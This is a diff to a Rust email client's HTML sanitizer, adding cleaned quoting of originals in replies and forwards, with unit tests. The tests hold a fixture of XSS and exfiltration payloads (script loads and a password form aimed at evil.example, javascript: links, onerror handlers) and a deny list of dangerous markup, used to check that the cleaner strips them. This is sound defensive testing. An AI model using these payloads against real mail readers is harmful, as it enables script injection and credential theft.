@@ -181,28 +181,16 @@ fn urlencode(s: &str) -> String {
     out
 }
 
-/// Sanitize an HTML email body.
-///
-/// * `message_id` — used to resolve `cid:` inline images.
-/// * `allow_remote_images` — when false, http(s) image sources are emptied
-///   and counted so the UI can offer a "show images" bar.
-pub fn sanitize_email_html(
-    html: &str,
-    message_id: i64,
-    allow_remote_images: bool,
-) -> SanitizedHtml {
-    // A shape that would cost the parser minutes or gigabytes is shown as
-    // the text it holds (see html_budget).
-    if crate::mail::html_budget::too_costly(html) {
-        return SanitizedHtml {
-            html: text_to_html(&crate::mail::parse::html_to_text(html)),
-            blocked_images: 0,
-        };
-    }
-    let blocked = Arc::new(AtomicUsize::new(0));
-    let blocked_in_filter = blocked.clone();
-
-    let tags: HashSet<&str> = [
+/// The cleaner every received mail goes through, whatever it is cleaned for:
+/// to be shown in the reading pane, or to be quoted in a reply. What may stay
+/// — which elements, which attributes, which styles, where a link may point —
+/// is decided here, once, so that the two can never drift apart. The one
+/// thing that differs is what becomes of a picture's address, which
+/// `image_src` answers: `None` takes the address away.
+fn email_cleaner(
+    image_src: impl Fn(&str) -> Option<String> + Send + Sync + 'static,
+) -> ammonia::Builder<'static> {
+    let tags: HashSet<&'static str> = [
         "a",
         "abbr",
         "b",
@@ -285,24 +273,51 @@ pub fn sanitize_email_html(
                 return None;
             }
             if element == "img" && attribute == "src" {
-                let lower = value.trim().to_lowercase();
-                if let Some(cid) = lower.strip_prefix("cid:") {
-                    return Some(Cow::Owned(cid_url(message_id, cid.trim())));
-                }
-                if lower.starts_with("data:image/") {
-                    return Some(Cow::Owned(value.to_string()));
-                }
-                if lower.starts_with("http://") || lower.starts_with("https://") {
-                    if allow_remote_images {
-                        return Some(Cow::Owned(value.to_string()));
-                    }
-                    blocked_in_filter.fetch_add(1, Ordering::Relaxed);
-                    return Some(Cow::Borrowed(""));
-                }
-                return None;
+                return image_src(value).map(Cow::Owned);
             }
             Some(Cow::Borrowed(value))
         });
+    builder
+}
+
+/// Sanitize an HTML email body.
+///
+/// * `message_id` — used to resolve `cid:` inline images.
+/// * `allow_remote_images` — when false, http(s) image sources are emptied
+///   and counted so the UI can offer a "show images" bar.
+pub fn sanitize_email_html(
+    html: &str,
+    message_id: i64,
+    allow_remote_images: bool,
+) -> SanitizedHtml {
+    // A shape that would cost the parser minutes or gigabytes is shown as
+    // the text it holds (see html_budget).
+    if crate::mail::html_budget::too_costly(html) {
+        return SanitizedHtml {
+            html: text_to_html(&crate::mail::parse::html_to_text(html)),
+            blocked_images: 0,
+        };
+    }
+    let blocked = Arc::new(AtomicUsize::new(0));
+    let blocked_in_filter = blocked.clone();
+
+    let builder = email_cleaner(move |value| {
+        let lower = value.trim().to_lowercase();
+        if let Some(cid) = lower.strip_prefix("cid:") {
+            return Some(cid_url(message_id, cid.trim()));
+        }
+        if lower.starts_with("data:image/") {
+            return Some(value.to_string());
+        }
+        if lower.starts_with("http://") || lower.starts_with("https://") {
+            if allow_remote_images {
+                return Some(value.to_string());
+            }
+            blocked_in_filter.fetch_add(1, Ordering::Relaxed);
+            return Some(String::new());
+        }
+        None
+    });
 
     let html = builder.clean(html).to_string();
     SanitizedHtml {
@@ -594,6 +609,24 @@ fn tag_name(tag: &str) -> &str {
 /// shape that would cost the parser minutes (see `html_budget`): the message
 /// then goes out as the plain text it always carries.
 pub fn outgoing_html(html: &str, own_images: &[&str]) -> Option<OutgoingHtml> {
+    let own = outgoing_body(html, own_images)?;
+    Some(OutgoingHtml {
+        html: outgoing_document(&own_block(&own.body), own.any_table),
+        images: own.images,
+    })
+}
+
+/// A draft's body, cleaned for sending, before anything is put around it.
+struct OutgoingBody {
+    body: String,
+    /// The content ids of the draft's own images it shows, each once, in the
+    /// order they appear.
+    images: Vec<String>,
+    any_table: bool,
+}
+
+/// The cleaning [`outgoing_html`] describes.
+fn outgoing_body(html: &str, own_images: &[&str]) -> Option<OutgoingBody> {
     if crate::mail::html_budget::too_costly(html) {
         return None;
     }
@@ -749,6 +782,22 @@ pub fn outgoing_html(html: &str, own_images: &[&str]) -> Option<OutgoingHtml> {
     if !anything {
         return None;
     }
+    Some(OutgoingBody {
+        body,
+        images,
+        any_table,
+    })
+}
+
+/// What the user wrote, in the message's plain default look, on a block of
+/// its own: mail programs that ignore a style on <body> still honour it
+/// here.
+fn own_block(body: &str) -> String {
+    format!("<div style=\"{OUTGOING_FONT}\">{body}</div>")
+}
+
+/// The complete HTML document a message is sent as, around `inside`.
+fn outgoing_document(inside: &str, any_table: bool) -> String {
     // Said once more for the cells themselves, for the mail programs that
     // take a table's font from neither the block around it nor the table.
     let head_style = if any_table {
@@ -756,14 +805,231 @@ pub fn outgoing_html(html: &str, own_images: &[&str]) -> Option<OutgoingHtml> {
     } else {
         String::new()
     };
-    // A plain default look, on a block of its own: mail programs that ignore
-    // a style on <body> still honour it here.
-    let html = format!(
+    format!(
         "<!DOCTYPE html>\r\n<html><head><meta http-equiv=\"Content-Type\" \
-         content=\"text/html; charset=utf-8\">{head_style}</head>\r\n<body><div \
-         style=\"{OUTGOING_FONT}\">{body}</div></body></html>\r\n"
-    );
-    Some(OutgoingHtml { html, images })
+         content=\"text/html; charset=utf-8\">{head_style}</head>\r\n<body>{inside}</body></html>\r\n"
+    )
+}
+
+/// The original a reply or forward quotes, cleaned (fork addition — see
+/// pcg/寫信格式設計.md, stage 3).
+pub struct QuotedHtml {
+    /// A stretch of HTML — every element in it closed, nothing in it that
+    /// could run or load from anywhere. Not a document.
+    pub html: String,
+    /// The content ids of the images it shows, each once, in the order they
+    /// appear.
+    pub images: Vec<String>,
+    any_table: bool,
+}
+
+/// Clean a received message's HTML to be quoted in a reply or a forward.
+///
+/// The rules are the reading pane's own ([`email_cleaner`]): what a message
+/// looks like when it is read is what it looks like quoted. Pictures are
+/// where the two part, because a quote is sent on:
+///
+/// * `images` names the pictures that may stay — the content id the HTML
+///   refers to one by (compared without regard to case), and the content id
+///   to write in its place. An `<img>` pointing at `cid:` + one of those is
+///   kept, pointing at the new id.
+/// * Every other `<img>` is taken out, tag and all: remote ones (a quote
+///   must not carry a sender's tracking pixel to the next reader, and mail
+///   that is sent holds its own pictures), `data:` ones, and a `cid:` that
+///   is not in `images`.
+///
+/// It is run when the quote is made, with the original's inline images
+/// mapped to fresh ids, and again on the stored result every time it is
+/// shown or sent, with the draft's own images mapped to themselves — what
+/// is stored is trusted no more than what arrived.
+///
+/// `None` when nothing a reader would see is left, or when the markup has a
+/// shape that would cost the parser minutes (see `html_budget`).
+pub fn quote_html(html: &str, images: &HashMap<String, String>) -> Option<QuotedHtml> {
+    quote_with(html, images, |id| format!("cid:{id}"))
+}
+
+/// A draft's stored quote as the composer shows it: cleaned once more, its
+/// images addressed through the `skim-cid` protocol (see `lib.rs`) instead
+/// of by `cid:`. Only the draft's own images (`own_images`) survive.
+pub fn quote_for_display(html: &str, own_images: &[&str], draft_id: i64) -> Option<String> {
+    quote_with(html, &own_map(own_images), |id| {
+        format!(
+            "http://skim-cid.localhost/draft/{draft_id}/{}",
+            urlencode(id)
+        )
+    })
+    .map(|quote| quote.html)
+}
+
+/// Each of a draft's own images, standing for itself.
+fn own_map(own_images: &[&str]) -> HashMap<String, String> {
+    own_images
+        .iter()
+        .map(|id| (id.to_string(), id.to_string()))
+        .collect()
+}
+
+fn quote_with(
+    html: &str,
+    images: &HashMap<String, String>,
+    address: impl Fn(&str) -> String,
+) -> Option<QuotedHtml> {
+    if crate::mail::html_budget::too_costly(html) {
+        return None;
+    }
+    let known: HashMap<String, String> = images
+        .iter()
+        .map(|(named, own)| (named.to_lowercase(), own.clone()))
+        .collect();
+    let clean = email_cleaner(move |value| {
+        let value = value.trim();
+        let named = value
+            .get(..4)
+            .filter(|scheme| scheme.eq_ignore_ascii_case("cid:"))
+            .map(|_| value[4..].trim())?;
+        known
+            .get(&named.to_lowercase())
+            .map(|own| format!("cid:{own}"))
+    })
+    .clean(html)
+    .to_string();
+
+    let mut out = String::with_capacity(clean.len());
+    let mut shown: Vec<String> = Vec::new();
+    // Whether anything a reader would see is left: a word or an image.
+    let mut anything = false;
+    let mut any_table = false;
+    for piece in pieces(&clean) {
+        match piece {
+            Piece::Tag(tag) if tag.starts_with("<img") => {
+                // Without a source it shows nothing (or a broken-image box):
+                // the filter above refused where it pointed.
+                let Some((before, (id, after))) = tag
+                    .split_once(" src=\"cid:")
+                    .and_then(|(before, rest)| Some((before, rest.split_once('"')?)))
+                else {
+                    continue;
+                };
+                // A content id made here is hex, `@` and a host name. One
+                // that is anything else is not written into a tag by hand.
+                if id.is_empty()
+                    || !id
+                        .bytes()
+                        .all(|b| b.is_ascii_alphanumeric() || b"@._-".contains(&b))
+                {
+                    continue;
+                }
+                if !shown.iter().any(|seen| seen == id) {
+                    shown.push(id.to_string());
+                }
+                out.push_str(before);
+                out.push_str(" src=\"");
+                out.push_str(&escape_text(&address(id)));
+                out.push('"');
+                out.push_str(after);
+                anything = true;
+            }
+            Piece::Tag(tag) => {
+                any_table |= tag_name(tag) == "table";
+                out.push_str(tag);
+            }
+            Piece::Text(text) => {
+                anything |= !text.trim().is_empty();
+                out.push_str(text);
+            }
+        }
+    }
+    anything.then_some(QuotedHtml {
+        html: out,
+        images: shown,
+        any_table,
+    })
+}
+
+/// The look of the block an original is quoted in: set in from the left
+/// behind a thin rule, the way mail programs draw a quote. The font is said
+/// here too, so that words the original left unstyled read like the rest of
+/// the message.
+const OUTGOING_QUOTE_STYLE: &str = concat!(
+    "margin:0 0 0 0.8ex;border-left:1px solid #cccccc;padding-left:1ex;",
+    outgoing_font!()
+);
+
+/// Text with the characters HTML reads as markup written out.
+fn escape_text(text: &str) -> String {
+    text.replace('&', "&amp;")
+        .replace('<', "&lt;")
+        .replace('>', "&gt;")
+        .replace('"', "&quot;")
+}
+
+/// Plain text as the HTML body of a draft writes it: escaped, a `<br>` for
+/// each line end. The same as the composer's own (`partsToHtml` in
+/// `src/lib/bodyHtml.ts`), so that text put into an HTML body from here
+/// reads back exactly as text typed there.
+pub fn text_as_html(text: &str) -> String {
+    text.replace('&', "&amp;")
+        .replace('<', "&lt;")
+        .replace('>', "&gt;")
+        .replace('\n', "<br>")
+}
+
+/// The HTML version of a message that quotes its original with its
+/// formatting: the user's own body, the "On … wrote:" line, and the original
+/// in a quote block.
+///
+/// * The body is cleaned exactly as [`outgoing_html`] cleans it. A body that
+///   is plain text (`body_html` is `None`, or holds nothing to show) is
+///   written out literally from `body_text` and put through the same
+///   cleaning, which keeps its spacing and makes its addresses links.
+/// * `head` is text, not markup.
+/// * `quote` — the draft's stored quote — is cleaned again by
+///   [`quote_html`]; of its images only the draft's own (`own_images`) stay.
+///   What comes out of that is a closed stretch of HTML, so nothing in it
+///   can end the block it is put in.
+///
+/// `None` when the quote has nothing left to show or would cost too much to
+/// parse: the caller then sends the message without an HTML quote.
+pub fn outgoing_html_quoting(
+    body_html: Option<&str>,
+    body_text: &str,
+    own_images: &[&str],
+    head: &str,
+    quote: &str,
+) -> Option<OutgoingHtml> {
+    let quoted = quote_html(quote, &own_map(own_images))?;
+    let own = body_html
+        .and_then(|html| outgoing_body(html, own_images))
+        .or_else(|| outgoing_body(&text_as_html(body_text), &[]));
+
+    let mut inside = String::with_capacity(quoted.html.len() + 512);
+    let mut images: Vec<String> = Vec::new();
+    let mut any_table = quoted.any_table;
+    if let Some(own) = own {
+        inside.push_str(&own_block(&own.body));
+        images = own.images;
+        any_table |= own.any_table;
+    }
+    let head = escape_text(head.trim());
+    if !head.is_empty() {
+        // A blank line between the user's last line and this one.
+        let gap = if inside.is_empty() { "" } else { "<br>" };
+        inside.push_str(&format!("<div style=\"{OUTGOING_FONT}\">{gap}{head}</div>"));
+    }
+    inside.push_str(&format!(
+        "<blockquote style=\"{OUTGOING_QUOTE_STYLE}\">{}</blockquote>",
+        quoted.html
+    ));
+    for id in quoted.images {
+        if !images.contains(&id) {
+            images.push(id);
+        }
+    }
+    Some(OutgoingHtml {
+        html: outgoing_document(&inside, any_table),
+        images,
+    })
 }
 
 /// Render a plain-text body as safe HTML: escape, linkify, preserve wrapping.
@@ -808,6 +1074,20 @@ fn linkify(text: &str) -> String {
     }
     out.push_str(rest);
     out
+}
+
+/// For tests of quoting: what a document says outside every `<blockquote>`,
+/// as an HTML parser reads it — markup removed, quote blocks removed with all
+/// they hold. Whatever of a quoted original turns up here got out of the
+/// block it was put in.
+#[cfg(test)]
+pub(crate) fn outside_blockquotes(html: &str) -> String {
+    ammonia::Builder::empty()
+        .tag_attributes(HashMap::new())
+        .clean_content_tags(["blockquote", "head", "style", "title", "script"].into())
+        .clean(html)
+        .to_string()
+        .replace(['\r', '\n'], "")
 }
 
 #[cfg(test)]
@@ -1489,5 +1769,532 @@ mod tests {
         let html = text_to_html("see <b> https://example.com/a.");
         assert!(html.contains("&lt;b&gt;"));
         assert!(html.contains("<a href=\"https://example.com/a\""));
+    }
+
+    // ---- Quoting the original of a reply or forward (stage 3) ----
+
+    /// The content id the quoted original's logo gets on the draft.
+    const LOGO: &str = "0123456789abcdef0123456789abcdef@skim.local";
+
+    fn renamed(pairs: &[(&str, &str)]) -> HashMap<String, String> {
+        pairs
+            .iter()
+            .map(|(named, own)| (named.to_string(), own.to_string()))
+            .collect()
+    }
+
+    /// A message the way a mail program writes one: fonts, colour, a table
+    /// with a merged cell, a link, a list.
+    const ORIGINAL: &str = "<div style=\"font-family:Calibri;font-size:11pt\">\
+        <p>Dear Alex,</p><p>Schedule <b>confirmed</b>, <font color=\"#c00000\">ship by Friday</font>, \
+        <span style=\"background-color:#ffff00\">see below</span>:</p>\
+        <table border=\"1\" cellpadding=\"4\" style=\"border-collapse:collapse\">\
+        <tr><th colspan=\"2\" bgcolor=\"#dddddd\">PO 4411</th></tr>\
+        <tr><td style=\"border:1px solid #000\">Outsole</td><td align=\"right\">1,200</td></tr></table>\
+        <ul><li>one</li><li><a href=\"https://example.com/po/4411\" title=\"PO\">the order</a></li></ul>\
+        <blockquote>earlier mail</blockquote></div>";
+
+    #[test]
+    fn a_quote_is_cleaned_by_the_rules_mail_is_read_under() {
+        // Without a picture in it, the quote of a message is letter for
+        // letter what the reading pane shows of it.
+        for html in [
+            ORIGINAL,
+            "<p onclick=\"evil()\" class=\"x\" id=\"y\">hi<script>alert(1)</script></p><style>p{color:red}</style>",
+            "<a href=\"javascript:alert(1)\">a</a><a href=\"data:text/html,x\">b</a><a href=\"mailto:a@b.c\">c</a>",
+            "<div style=\"position:fixed;color:red;background:url(https://x/t.png)\">styled</div>",
+            "<form action=\"https://evil.example\"><input name=\"q\">in a form</form>",
+            "<h1>Title</h1><pre>a  b\n c</pre><center>mid</center><hr>",
+        ] {
+            let quote = quote_html(html, &HashMap::new()).expect("something to quote");
+            assert_eq!(quote.html, sanitize_email_html(html, 1, true).html, "{html}");
+            assert!(quote.images.is_empty());
+        }
+        let quote = quote_html(ORIGINAL, &HashMap::new()).unwrap();
+        for kept in [
+            "<b>confirmed</b>",
+            "<font color=\"#c00000\">ship by Friday</font>",
+            "<span style=\"background-color:#ffff00\">see below</span>",
+            "<table border=\"1\" cellpadding=\"4\" style=\"border-collapse:collapse\">",
+            "<th colspan=\"2\" bgcolor=\"#dddddd\">PO 4411</th>",
+            "<td style=\"border:1px solid #000\">Outsole</td>",
+            "<td align=\"right\">1,200</td>",
+            "<li>one</li>",
+            "<a href=\"https://example.com/po/4411\" title=\"PO\" rel=\"noopener noreferrer\">the order</a>",
+            "<blockquote>earlier mail</blockquote>",
+            "font-family:Calibri;font-size:11pt",
+        ] {
+            assert!(quote.html.contains(kept), "{kept} in {}", quote.html);
+        }
+    }
+
+    #[test]
+    fn a_quote_takes_the_originals_own_pictures_and_no_others() {
+        let html = "<p>Logo:</p><img src=\"cid:Logo@CORP.example\" alt=\"Acme\" width=\"120\" height=\"40\">\
+            <img src=\"https://tracker.example/open.gif?u=42\" width=\"1\" height=\"1\">\
+            <img src=\"http://cdn.example/banner.png\">\
+            <img src=\"data:image/png;base64,iVBORw0KGgo=\">\
+            <img src=\"cid:not-in-this-mail\">\
+            <img src=\"file:///c:/secret.png\"><img src=\"//cdn.example/x.png\"><img alt=\"no source\">\
+            <p>again <img src=\" CID:logo@corp.EXAMPLE \"> and a chart <img src=\"cid:chart\"></p>";
+        let quote = quote_html(
+            html,
+            &renamed(&[("logo@corp.example", LOGO), ("Chart", "c2@skim.local")]),
+        )
+        .unwrap();
+        // The original's pictures point at the ids they were given here,
+        // however the HTML spelled the old ones.
+        assert_eq!(
+            quote.images,
+            vec![LOGO.to_string(), "c2@skim.local".to_string()],
+            "{}",
+            quote.html
+        );
+        assert!(
+            quote.html.contains(&format!(
+                "<img src=\"cid:{LOGO}\" alt=\"Acme\" width=\"120\" height=\"40\">"
+            )),
+            "{}",
+            quote.html
+        );
+        assert_eq!(quote.html.matches("<img").count(), 3, "{}", quote.html);
+        assert_eq!(quote.html.matches(&format!("cid:{LOGO}")).count(), 2);
+        // Nothing of the other pictures is left: not the address, not the tag.
+        for gone in [
+            "tracker.example",
+            "cdn.example",
+            "data:",
+            "base64",
+            "not-in-this-mail",
+            "file:",
+            "corp.example",
+            "CORP",
+            "no source",
+            "src=\"\"",
+        ] {
+            assert!(!quote.html.contains(gone), "{gone} in {}", quote.html);
+        }
+        // With no pictures known, none stay — and the words still do.
+        let bare = quote_html(html, &HashMap::new()).unwrap();
+        assert!(!bare.html.contains("<img"), "{}", bare.html);
+        assert!(bare.images.is_empty());
+        assert!(bare.html.contains("<p>Logo:</p>"), "{}", bare.html);
+    }
+
+    /// Everything a hostile original could try to bring into a message sent
+    /// under the user's name.
+    const HOSTILE: &str = "<p onclick=\"steal()\" onmouseover=\"x()\">words</p>\
+        <script>alert(1)</script><SCRIPT SRC=\"https://evil.example/x.js\"></SCRIPT>\
+        <style>@import url(https://evil.example/x.css);p{background:url(https://evil.example/t.png)}</style>\
+        <link rel=\"stylesheet\" href=\"https://evil.example/x.css\">\
+        <meta http-equiv=\"refresh\" content=\"0;url=https://evil.example\">\
+        <base href=\"https://evil.example/\">\
+        <a href=\"javascript:alert(1)\">js</a><a href=\"JaVaScRiPt:alert(1)\">js2</a>\
+        <a href=\"data:text/html;base64,PHNjcmlwdD4=\">data</a><a href=\"vbscript:x\">vb</a>\
+        <a href=\"https://ok.example/\" onclick=\"x()\" target=\"_top\">ok</a>\
+        <form action=\"https://evil.example/post\" method=\"post\"><input type=\"password\" name=\"p\">\
+        <button formaction=\"https://evil.example\">go</button><textarea>t</textarea><select><option>o</option></select></form>\
+        <iframe src=\"https://evil.example/\"></iframe><iframe srcdoc=\"&lt;script&gt;alert(1)&lt;/script&gt;\"></iframe>\
+        <object data=\"https://evil.example/x.swf\"></object><embed src=\"https://evil.example/x.swf\">\
+        <svg onload=\"alert(1)\"><image href=\"https://evil.example/t.png\"/><script>alert(2)</script></svg>\
+        <math><mi xlink:href=\"javascript:alert(1)\">m</mi></math>\
+        <video src=\"https://evil.example/v.mp4\" poster=\"https://evil.example/p.png\"></video>\
+        <audio src=\"https://evil.example/a.mp3\"></audio>\
+        <img src=\"https://evil.example/pixel.gif\" onerror=\"alert(1)\" srcset=\"https://evil.example/2x.png 2x\">\
+        <img src=\"x\" onerror=\"alert(1)\"><img src=\"cid:someone-elses\"><img src=\"javascript:alert(1)\">\
+        <div style=\"background-image:url(https://evil.example/bg.png);behavior:url(x.htc);\
+        width:expression(alert(1));position:fixed;top:0\">styled</div>\
+        <table background=\"https://evil.example/bg.png\"><tr><td background=\"https://evil.example/c.png\">cell</td></tr></table>\
+        <body background=\"https://evil.example/b.png\" onload=\"alert(1)\">\
+        <div id=\"clobber\" class=\"c\" name=\"n\" contenteditable=\"true\" data-x=\"1\">attrs</div>";
+
+    /// What must not be in anything that is sent or shown.
+    const NEVER: &[&str] = &[
+        "<script",
+        "</script",
+        "alert(",
+        "steal(",
+        "onclick",
+        "onmouseover",
+        "onerror",
+        "onload",
+        "javascript:",
+        "vbscript:",
+        "data:",
+        "evil.example",
+        "<style",
+        "<link",
+        "<meta http-equiv=\"refresh\"",
+        "<base",
+        "<form",
+        "<input",
+        "<button",
+        "<textarea",
+        "<select",
+        "<iframe",
+        "srcdoc",
+        "<object",
+        "<embed",
+        "<svg",
+        "<math",
+        "<video",
+        "<audio",
+        "srcset",
+        "someone-elses",
+        "url(",
+        "expression(",
+        "behavior",
+        "position",
+        "background=",
+        "contenteditable",
+        "clobber",
+        "target=",
+        "@import",
+    ];
+
+    #[test]
+    fn a_quote_cannot_act_load_or_point_anywhere_it_should_not() {
+        let quote = quote_html(HOSTILE, &renamed(&[("logo", LOGO)])).unwrap();
+        let lower = quote.html.to_lowercase();
+        for never in NEVER {
+            assert!(
+                !lower.contains(&never.to_lowercase()),
+                "{never} in {}",
+                quote.html
+            );
+        }
+        assert!(!lower.contains("<img"), "{}", quote.html);
+        assert!(quote.images.is_empty());
+        // The harmless parts are still there.
+        for kept in ["words", "styled", "cell", "attrs"] {
+            assert!(quote.html.contains(kept), "{kept} in {}", quote.html);
+        }
+        assert!(
+            quote
+                .html
+                .contains("<a href=\"https://ok.example/\" rel=\"noopener noreferrer\">ok</a>"),
+            "{}",
+            quote.html
+        );
+    }
+
+    #[test]
+    fn a_quote_is_none_when_nothing_is_left_or_it_costs_too_much() {
+        for nothing in [
+            "",
+            "   ",
+            "<script>alert(1)</script>",
+            "<style>p{}</style><div> </div>",
+            "<img src=\"https://tracker.example/p.gif\">",
+            "<img src=\"cid:unknown\"><br>",
+        ] {
+            assert!(
+                quote_html(nothing, &HashMap::new()).is_none(),
+                "{nothing:?}"
+            );
+        }
+        // An image alone is something to quote.
+        let only = quote_html("<img src=\"cid:logo\">", &renamed(&[("logo", LOGO)])).unwrap();
+        assert_eq!(only.images, vec![LOGO.to_string()]);
+        // The nesting html_budget refuses to parse.
+        let deep = "<div>".repeat(4000) + "words";
+        assert!(quote_html(&deep, &HashMap::new()).is_none());
+    }
+
+    #[test]
+    fn a_stored_quote_is_cleaned_again_whatever_it_holds() {
+        // What is on the draft was cleaned when it was made. Run again on a
+        // row that says otherwise, the cleaner trusts none of it.
+        let own = renamed(&[(LOGO, LOGO)]);
+        let stored = format!(
+            "<p>ok</p><img src=\"cid:{LOGO}\"><img src=\"cid:other@skim.local\">\
+             <img src=\"https://tracker.example/p.gif\">{HOSTILE}"
+        );
+        let quote = quote_html(&stored, &own).unwrap();
+        assert_eq!(quote.images, vec![LOGO.to_string()]);
+        assert_eq!(quote.html.matches("<img").count(), 1, "{}", quote.html);
+        let lower = quote.html.to_lowercase();
+        for never in NEVER {
+            assert!(
+                !lower.contains(&never.to_lowercase()),
+                "{never} in {}",
+                quote.html
+            );
+        }
+        assert!(!lower.contains("other@skim.local") && !lower.contains("tracker"));
+        // And cleaning what was already clean changes nothing.
+        let once = quote_html(ORIGINAL, &HashMap::new()).unwrap().html;
+        assert_eq!(quote_html(&once, &HashMap::new()).unwrap().html, once);
+        let with_image = quote_html(&format!("<p>x</p><img src=\"cid:{LOGO}\" alt=\"\">"), &own)
+            .unwrap()
+            .html;
+        assert_eq!(quote_html(&with_image, &own).unwrap().html, with_image);
+    }
+
+    #[test]
+    fn an_image_id_that_is_not_one_of_ours_is_not_written_by_hand() {
+        // Content ids are made here and are plain. Should one ever not be,
+        // the picture goes rather than its id into a tag.
+        let odd = renamed(&[("logo", "a b\"><script>@skim.local"), ("ok", LOGO)]);
+        let quote = quote_html("<img src=\"cid:logo\"><img src=\"cid:ok\">words", &odd).unwrap();
+        assert_eq!(quote.images, vec![LOGO.to_string()]);
+        assert_eq!(quote.html.matches("<img").count(), 1, "{}", quote.html);
+        assert!(!quote.html.contains("script"), "{}", quote.html);
+    }
+
+    #[test]
+    fn the_composer_is_shown_a_quote_through_the_drafts_own_image_address() {
+        let stored = format!(
+            "<p>Logo:</p><img src=\"cid:{LOGO}\" alt=\"Acme\"><img src=\"cid:other@skim.local\">\
+             <img src=\"https://tracker.example/p.gif\"><script>alert(1)</script>"
+        );
+        let shown = quote_for_display(&stored, &[LOGO], 7).unwrap();
+        assert_eq!(
+            shown,
+            format!(
+                "<p>Logo:</p><img src=\"http://skim-cid.localhost/draft/7/{}\" alt=\"Acme\">",
+                LOGO.replace('@', "%40")
+            )
+        );
+        assert!(quote_for_display("<script>x</script>", &[LOGO], 7).is_none());
+    }
+
+    #[test]
+    fn text_is_written_as_the_composer_writes_it() {
+        // The mirror of `partsToHtml` in src/lib/bodyHtml.ts.
+        assert_eq!(
+            text_as_html("a < b & c > d\n\n\"q\" 'q'\n> quoted"),
+            "a &lt; b &amp; c &gt; d<br><br>\"q\" 'q'<br>&gt; quoted"
+        );
+        assert_eq!(text_as_html(""), "");
+    }
+
+    const HEAD: &str = "On 2026-12-23 09:14, Kiya <kiya@asics.com> wrote:";
+
+    #[test]
+    fn a_reply_puts_the_body_the_head_line_and_the_quote_in_a_block() {
+        let out = outgoing_html_quoting(
+            None,
+            "Hi Kiya,\n  1. noted\nsee https://example.com/a & <b>\n\n-- \nAlex",
+            &[],
+            HEAD,
+            "<p>Schedule <b>confirmed</b>.</p>",
+        )
+        .unwrap();
+        assert_eq!(
+            out.html,
+            format!(
+                "<!DOCTYPE html>\r\n<html><head><meta http-equiv=\"Content-Type\" \
+                 content=\"text/html; charset=utf-8\"></head>\r\n<body>\
+                 <div style=\"{OUTGOING_FONT}\">Hi Kiya,<br>&nbsp;&nbsp;1. noted<br>\
+                 see <a href=\"https://example.com/a\" rel=\"noopener noreferrer\">https://example.com/a</a> \
+                 &amp; &lt;b&gt;<br><br>-- <br>Alex</div>\
+                 <div style=\"{OUTGOING_FONT}\"><br>On 2026-12-23 09:14, Kiya &lt;kiya@asics.com&gt; wrote:</div>\
+                 <blockquote style=\"margin:0 0 0 0.8ex;border-left:1px solid #cccccc;padding-left:1ex;{OUTGOING_FONT}\">\
+                 <p>Schedule <b>confirmed</b>.</p></blockquote></body></html>\r\n"
+            )
+        );
+        assert!(out.images.is_empty());
+
+        // Nothing typed (a bare forward): the head line and the quote.
+        for blank in ["", "\n\n", "   "] {
+            let bare = outgoing_html_quoting(None, blank, &[], HEAD, "<p>x</p>").unwrap();
+            assert!(
+                bare.html.contains(&format!(
+                    "<body><div style=\"{OUTGOING_FONT}\">On 2026-12-23 09:14, Kiya &lt;kiya@asics.com&gt; wrote:</div><blockquote"
+                )),
+                "{}",
+                bare.html
+            );
+        }
+        // A quote with nothing in it is no quote: the caller sends without.
+        assert!(outgoing_html_quoting(None, "hi", &[], HEAD, "<script>x</script>").is_none());
+        assert!(outgoing_html_quoting(None, "hi", &[], HEAD, "").is_none());
+    }
+
+    #[test]
+    fn a_reply_shows_the_bodys_pictures_and_the_quotes() {
+        let body = format!("see:<br><img src=\"cid:{SHOT}\" alt=\"\"><br>{TABLE}");
+        let quote = format!(
+            "<p>Logo <img src=\"cid:{LOGO}\"></p><img src=\"cid:{SHOT}\"><img src=\"cid:gone@skim.local\">\
+             <table><tr><td>q</td></tr></table>"
+        );
+        let out =
+            outgoing_html_quoting(Some(&body), "see:\n", &[SHOT, LOGO], HEAD, &quote).unwrap();
+        // The body's first, then the quote's, each once.
+        assert_eq!(out.images, vec![SHOT.to_string(), LOGO.to_string()]);
+        let (own, quoted) = out.html.split_once("<blockquote").unwrap();
+        // The body went through the composer's own narrow cleaning …
+        assert!(
+            own.contains(&format!("see:<br><img src=\"cid:{SHOT}\"")),
+            "{own}"
+        );
+        assert!(
+            own.contains(&format!("<table style=\"{OUTGOING_TABLE_STYLE}\">")),
+            "{own}"
+        );
+        // … and the quote through the reader's: its table is left as it came.
+        assert!(
+            quoted.contains("<table><tbody><tr><td>q</td></tr></tbody></table>"),
+            "{quoted}"
+        );
+        assert!(
+            quoted.contains(&format!("<img src=\"cid:{LOGO}\">")),
+            "{quoted}"
+        );
+        assert!(!quoted.contains("gone@skim.local"), "{quoted}");
+        // A table anywhere in the message: the font is said for cells too.
+        assert!(out.html.contains("<style>table,td,th{"), "{}", out.html);
+        let plain =
+            outgoing_html_quoting(None, "hi", &[], HEAD, "<table><tr><td>q</td></tr></table>")
+                .unwrap();
+        assert!(plain.html.contains("<style>table,td,th{"), "{}", plain.html);
+        let none = outgoing_html_quoting(None, "hi", &[], HEAD, "<p>q</p>").unwrap();
+        assert!(!none.html.contains("<style"), "{}", none.html);
+
+        // A body whose HTML holds nothing to show is sent from its text.
+        let empty =
+            outgoing_html_quoting(Some("<script>x</script>"), "typed", &[], HEAD, "<p>q</p>")
+                .unwrap();
+        assert!(
+            empty
+                .html
+                .contains(&format!("<div style=\"{OUTGOING_FONT}\">typed</div>")),
+            "{}",
+            empty.html
+        );
+    }
+
+    #[test]
+    fn the_head_line_is_text_whatever_a_sender_calls_themselves() {
+        let out = outgoing_html_quoting(
+            None,
+            "hi",
+            &[],
+            "On 2026-12-23 09:14, \"><script>alert(1)</script><img src=x onerror=alert(2)> </div></body> <a@b.c> wrote:",
+            "<p>q</p>",
+        )
+        .unwrap();
+        assert!(!out.html.contains("<script"), "{}", out.html);
+        assert!(!out.html.contains("<img"), "{}", out.html);
+        assert!(
+            out.html.contains(
+                "&quot;&gt;&lt;script&gt;alert(1)&lt;/script&gt;&lt;img src=x onerror=alert(2)&gt; \
+                 &lt;/div&gt;&lt;/body&gt; &lt;a@b.c&gt; wrote:</div><blockquote"
+            ),
+            "{}",
+            out.html
+        );
+        assert_eq!(out.html.matches("</body>").count(), 1);
+    }
+
+    /// Originals written to end the block they are quoted in, each with a
+    /// word after the attempt that must stay inside.
+    pub(crate) const BREAKOUTS: &[&str] = &[
+        "</blockquote>ESCAPED",
+        "</blockquote></blockquote></blockquote>ESCAPED",
